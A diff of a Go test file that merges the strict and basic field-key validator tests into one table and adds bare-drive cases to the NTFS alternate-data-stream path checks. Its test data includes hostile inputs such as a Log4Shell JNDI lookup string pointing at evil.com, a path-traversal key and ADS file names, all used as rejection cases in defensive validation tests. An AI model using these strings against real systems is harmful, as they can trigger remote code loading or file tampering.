@@ -87,6 +87,11 @@ func TestValidateNoADS(t *testing.T) {
 		{"ADS after extension", "app.log:hidden.exe", true},
 		{"ADS $DATA", "app.log:$DATA", true},
 		{"drive-relative colon still flagged", "C:logs", true},
+		// Bare drive references have no stream name to flag ("C:" resolves to
+		// that drive's current directory; a lone letter has no colon at all).
+		{"bare drive", "C:", false},
+		{"bare lowercase drive", "z:", false},
+		{"single letter no colon", "c", false},
 		// A colon at position 0 is NOT treated as ADS (colonIdx <= 0 guard);
 		// pinned here so a tightening of that guard is a conscious change.
 		{"leading colon currently allowed", ":stream", false},
@@ -293,70 +298,45 @@ func TestDetectHomographAttack(t *testing.T) {
 	}
 }
 
-func TestValidateFieldKeyStrict(t *testing.T) {
+// TestValidateFieldKey merges the strict and basic field-key validators into
+// one table so the strictness deltas (leading digit, spaces, special chars,
+// traversal, Log4Shell) sit one column apart instead of in separate suites.
+func TestValidateFieldKey(t *testing.T) {
 	tests := []struct {
-		name    string
-		key     string
-		wantErr bool
+		name          string
+		key           string
+		strictWantErr bool
+		basicWantErr  bool
 	}{
-		{"valid key", "user_id", false},
-		{"valid with underscore", "user_name", false},
-		{"valid with hyphen", "user-name", false},
-		{"valid with dot", "user.name", false},
-		{"valid mixed", "user_name.first", false},
-		{"empty key", "", true},
-		{"starts with digit", "1user", true},
-		{"contains space", "user name", true},
-		{"contains special char", "user@name", true},
-		{"path traversal", "user../name", true},
-		{"too long", strings.Repeat("a", 257), true},
-		{"null byte", "user\x00name", true},
-		{"log4shell pattern", "${jndi:ldap://evil.com}", true},
-		{"control character", "user\x01name", true},
+		// Shared rejections
+		{"empty key", "", true, true},
+		{"too long", strings.Repeat("a", 257), true, true},
+		{"null byte", "user\x00name", true, true},
+		{"control character", "user\x01name", true, true},
+
+		// Valid in both modes
+		{"valid key", "user_id", false, false},
+		{"valid with underscore", "user_name", false, false},
+		{"valid with hyphen", "user-name", false, false},
+		{"valid with dot", "user.name", false, false},
+		{"valid mixed", "user_name.first", false, false},
+
+		// Strictness deltas: strict rejects, basic allows
+		{"starts with digit", "1user", true, false},
+		{"contains space", "user name", true, false},
+		{"contains special char", "user@name", true, false},
+		{"path traversal", "user../name", true, false},
+		{"log4shell pattern", "${jndi:ldap://evil.com}", true, false},
 	}
 
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
-			err := ValidateFieldKeyStrict(tt.key)
-			if (err != nil) != tt.wantErr {
-				t.Errorf("ValidateFieldKeyStrict(%q) error = %v, wantErr %v", tt.key, err, tt.wantErr)
+			if err := ValidateFieldKeyStrict(tt.key); (err != nil) != tt.strictWantErr {
+				t.Errorf("ValidateFieldKeyStrict(%q) error = %v, wantErr %v", tt.key, err, tt.strictWantErr)
+			}
+			if err := ValidateFieldKeyBasic(tt.key); (err != nil) != tt.basicWantErr {
+				t.Errorf("ValidateFieldKeyBasic(%q) error = %v, wantErr %v", tt.key, err, tt.basicWantErr)
 			}
 		})
-	}
-}
-
-func TestValidateFieldKeyBasic(t *testing.T) {
-	tests := []struct {
-		name    string
-		key     string
-		wantErr bool
-	}{
-		{"valid key", "user_id", false},
-		{"valid with spaces", "user name", false},
-		{"valid with special chars", "user@name", false},
-		{"empty key", "", true},
-		{"too long", strings.Repeat("a", 257), true},
-		{"null byte", "user\x00name", true},
-		{"control character", "user\x01name", true},
-		{"starts with digit", "1user", false}, // Basic allows digits at start
-	}
-
-	for _, tt := range tests {
-		t.Run(tt.name, func(t *testing.T) {
-			err := ValidateFieldKeyBasic(tt.key)
-			if (err != nil) != tt.wantErr {
-				t.Errorf("ValidateFieldKeyBasic(%q) error = %v, wantErr %v", tt.key, err, tt.wantErr)
-			}
-		})
-	}
-}
-
-// TestValidateNoADSBareDrive pins the bare drive reference ("C:") passing
-// ADS validation — it has no stream name to flag.
-func TestValidateNoADSBareDrive(t *testing.T) {
-	for _, path := range []string{"C:", "z:", `C:`, "c"} {
-		if err := validateNoADS(path); err != nil {
-			t.Errorf("validateNoADS(%q) error = %v, want nil", path, err)
-		}
 	}
 }
